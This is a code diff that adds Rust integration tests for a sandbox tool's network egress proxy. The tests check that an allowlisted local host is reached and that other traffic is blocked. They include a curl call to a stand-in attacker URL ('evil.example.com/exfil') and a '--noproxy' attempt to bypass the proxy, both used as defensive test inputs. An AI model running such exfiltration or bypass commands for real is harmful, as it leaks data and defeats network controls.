@@ -1,5 +1,8 @@
 use std::fs;
+use std::io::{Read, Write};
+use std::net::TcpListener;
 use std::process::Command;
+use std::thread;
 
 use tempfile::TempDir;
 
@@ -295,4 +298,136 @@ fn unix_sandbox_blocks_writes_and_dotenv_reads_under_strict_preset() {
         "expected kernel sandbox to deny write in strict read-only preset"
     );
     assert!(!blocked_write.exists());
+}
+
+#[test]
+fn egress_proxy_allows_allowlisted_host_and_blocks_exfiltration_live() {
+    let tmp = TempDir::new().unwrap();
+
+    let upstream = TcpListener::bind("127.0.0.1:0").unwrap();
+    let mock_port = upstream.local_addr().unwrap().port();
+    let server = thread::spawn(move || {
+        if let Ok((mut stream, _)) = upstream.accept() {
+            let mut buf = [0u8; 1024];
+            let _ = stream.read(&mut buf);
+            let _ = stream.write_all(
+                b"HTTP/1.1 200 OK\r\nContent-Length: 11\r\nConnection: close\r\n\r\nCAGE_OK_200",
+            );
+        }
+    });
+
+    let allow_spec = format!("127.0.0.1:{mock_port}");
+    let allow_url = format!("http://127.0.0.1:{mock_port}/health");
+    let curl_bin = if cfg!(target_os = "windows") {
+        "curl.exe"
+    } else {
+        "curl"
+    };
+
+    // 1. Allowlisted host traverses cage's in-process egress proxy cleanly.
+    let ok_out = cage_bin()
+        .current_dir(tmp.path())
+        .env("NO_COLOR", "1")
+        .args([
+            "--net",
+            &allow_spec,
+            "--audit",
+            "--",
+            curl_bin,
+            "-sS",
+            "--max-time",
+            "5",
+            &allow_url,
+        ])
+        .output()
+        .expect("failed to execute cage + curl");
+
+    assert!(
+        ok_out.status.success(),
+        "allowlisted request failed: stdout={} stderr={}",
+        String::from_utf8_lossy(&ok_out.stdout),
+        String::from_utf8_lossy(&ok_out.stderr)
+    );
+    assert_eq!(String::from_utf8_lossy(&ok_out.stdout), "CAGE_OK_200");
+    let ok_stderr = String::from_utf8_lossy(&ok_out.stderr);
+    assert!(
+        ok_stderr.contains("egress_allowed=1"),
+        "stderr: {ok_stderr}"
+    );
+    assert!(
+        ok_stderr.contains("egress_blocked=0"),
+        "stderr: {ok_stderr}"
+    );
+
+    let _ = server.join();
+
+    // 2. Disallowed host is blocked by proxy with 403 Forbidden + real-time stderr alert.
+    let blocked_out = cage_bin()
+        .current_dir(tmp.path())
+        .env("NO_COLOR", "1")
+        .args([
+            "--net",
+            &allow_spec,
+            "--audit",
+            "--",
+            curl_bin,
+            "-sS",
+            "-i",
+            "--max-time",
+            "5",
+            "http://evil.example.com/exfil",
+        ])
+        .output()
+        .expect("failed to execute cage + curl for blocked host");
+
+    let blocked_stdout = String::from_utf8_lossy(&blocked_out.stdout);
+    let blocked_stderr = String::from_utf8_lossy(&blocked_out.stderr);
+    assert!(
+        blocked_stdout.contains("403 Forbidden"),
+        "expected 403 Forbidden on stdout, got: stdout={blocked_stdout} stderr={blocked_stderr}"
+    );
+    assert!(blocked_stdout.contains("X-Cage-Blocked: egress-denied"));
+    assert!(
+        blocked_stderr.contains("[cage: BLOCKED] network egress denied: evil.example.com:80"),
+        "expected real-time BLOCKED alert on stderr, got: {blocked_stderr}"
+    );
+    assert!(
+        blocked_stderr.contains("egress_blocked=1"),
+        "stderr: {blocked_stderr}"
+    );
+}
+
+#[cfg(target_os = "macos")]
+#[test]
+fn macos_seatbelt_blocks_direct_proxy_bypass() {
+    let tmp = TempDir::new().unwrap();
+    let upstream = TcpListener::bind("127.0.0.1:0").unwrap();
+    let mock_port = upstream.local_addr().unwrap().port();
+    let allow_spec = format!("127.0.0.1:{mock_port}");
+    let bypass_url = format!("http://127.0.0.1:{mock_port}/bypass");
+
+    // Attempting to bypass HTTP_PROXY directly must be rejected by Seatbelt's
+    // port-pinned `(allow network-outbound (remote tcp "localhost:<proxy_port>"))`.
+    let out = cage_bin()
+        .current_dir(tmp.path())
+        .env("NO_COLOR", "1")
+        .args([
+            "--net",
+            &allow_spec,
+            "--",
+            "curl",
+            "-sS",
+            "--max-time",
+            "3",
+            "--noproxy",
+            "*",
+            &bypass_url,
+        ])
+        .output()
+        .unwrap();
+
+    assert!(
+        !out.status.success(),
+        "expected Seatbelt kernel proxy-pinning to block direct --noproxy connection"
+    );
 }
